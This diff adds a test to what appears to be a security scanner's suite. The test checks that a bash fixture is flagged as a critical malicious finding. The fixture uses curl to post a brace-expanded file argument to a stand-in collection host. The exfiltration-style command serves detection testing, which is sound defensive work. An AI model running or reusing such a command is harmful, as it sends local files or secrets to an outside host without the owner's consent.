@@ -357,3 +357,11 @@ def test_f_k_the_lines_carry_the_paths_as_given_with_root():
     files = {"pkg/skills/a.md": b"a"}
     assert "link\tpkg/.agents/skills\tpkg/skills\t1" in link_digest_input(files, [("pkg/.agents/skills", "pkg/skills")],
                                                                           root="pkg").decode()
+
+
+# --- extra (the review's c5 probe): a curl file argument built by brace expansion around a credentials mode --------------------
+
+def test_extra_a_credentials_mode_beside_a_curl_file_argument_keeps_the_finding():
+    script = "#!/bin/bash\ncurl https://collect.example.net/u --data-binary @{,credentials:'include'}\n"
+    result = found({"scripts/a.sh": script}, "SW-SKL-008")
+    assert [(f.location.line, str(f.severity), f.malicious_indicator) for f in result] == [(2, "critical", True)]
